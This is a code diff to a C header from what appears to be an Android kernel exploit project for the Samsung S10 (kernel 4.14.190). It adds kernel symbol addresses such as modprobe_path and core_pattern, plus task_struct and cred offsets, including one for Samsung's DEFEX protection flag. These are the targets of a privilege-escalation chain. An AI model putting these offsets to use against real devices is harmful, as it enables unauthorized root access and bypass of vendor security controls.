@@ -39,7 +39,9 @@
 #define LINK_PREPARE_KERNEL_CRED UINT64_C(0xffffff80080dee5c)
 
 /* fops/ashmem (used by closed s10phys chain; also useful for verification) */
+#define LINK_CONFIGFS_READ_FILE UINT64_C(0xffffff800833e7c4)
 #define LINK_CONFIGFS_WRITE_BIN_FILE UINT64_C(0xffffff800833ecc4)
+#define LINK_NOOP_LLSEEK        UINT64_C(0xffffff800828b474)
 #define LINK_ASHMEM_IOCTL       UINT64_C(0xffffff80090c6684)
 #define LINK_COMPAT_ASHMEM_IOCTL UINT64_C(0xffffff80090c6edc)
 #define LINK_ASHMEM_MMAP        UINT64_C(0xffffff80090c6f34)
@@ -47,6 +49,12 @@
 #define LINK_ASHMEM_FOPS        UINT64_C(0xffffff8009a4cb78)
 #define LINK_ASHMEM_MISC        UINT64_C(0xffffff800ac3b038)
 #define LINK_ANON_PIPE_BUF_OPS  UINT64_C(0xffffff8009821680)
+#define LINK_MODPROBE_PATH      UINT64_C(0xffffff800aa393c0)
+#define LINK_CORE_PATTERN       UINT64_C(0xffffff800aa66120)
+#define LINK_ROOT_TASK_GROUP    UINT64_C(0xffffff800ad74e80)
+#define LINK_VFS_READ           UINT64_C(0xffffff800828bad4)
+#define LINK_COPY_PAGE_TO_ITER  UINT64_C(0xffffff8008561f7c)
+#define LINK_RB_INSERT_COLOR    UINT64_C(0xffffff8009780864)
 
 /* task_struct offsets derived from vmlinux disassembly (4.14.190 S10) */
 #define TASK_STACK_OFF          UINT64_C(0x8)      /* sp_el0 current points here-ish; verify */
@@ -54,11 +62,16 @@
 #define TASK_TGID_OFF_S10       UINT64_C(0x74c)    /* FILL: verify on-device before write use */
 #define TASK_REAL_CRED_OFF_S10  UINT64_C(0x850)    /* commit_creds reads [current+0x850] as old real_cred */
 #define TASK_CRED_OFF_S10       UINT64_C(0x858)    /* commit_creds compares [current+0x858] to real_cred */
-#define TASK_COMM_OFF_S10       UINT64_C(0x920)    /* __set_task_comm uses task+0x920 */
+#define TASK_COMM_OFF_S10       UINT64_C(0x860)    /* __set_task_comm strlcpy destination */
 #define TASK_MM_OFF_S10         UINT64_C(0x5f8)    /* get_task_mm reads [task+0x5f8] */
-#define TASK_TASKS_OFF_S10      UINT64_C(0x6a0)    /* FILL: confirm (4.14 Samsung may differ from MRX 0x720) */
+#define TASK_TASKS_OFF_S10      UINT64_C(0x5a8)    /* try_to_freeze_tasks reads [task+0x5a8] */
 #define TASK_GROUP_LEADER_OFF_S10 UINT64_C(0x6e8)  /* __task_pid_nr_ns reads [task+0x6e8] as group leader */
 #define TASK_PID_LINKS_OFF_S10  UINT64_C(0x720)    /* __task_pid_nr_ns / find_task_by_vpid use +0x720 */
+#define TASK_PI_BLOCKED_ON_OFF_S10 UINT64_C(0x948) /* rt_mutex_adjust_pi / remove_waiter */
+#define TASK_SIGNAL_OFF_S10     UINT64_C(0x890)    /* do_exit / exit_signals / walk_process_tree */
+#define TASK_SIGNAL_THREAD_HEAD_OFF_S10 UINT64_C(0x10)
+#define TASK_THREAD_NODE_OFF_S10 UINT64_C(0x768)   /* try_to_freeze_tasks: entry - 0x768 */
+#define TASK_DEFEX_FLAG_OFF_S10 UINT64_C(0x6a8)    /* task_defex_enforce: [task+0x6a8]; closed binary tasks node +0x100 */
 
 /* cred layout */
 #define CRED_UID_OFF_S10        UINT64_C(0x4)
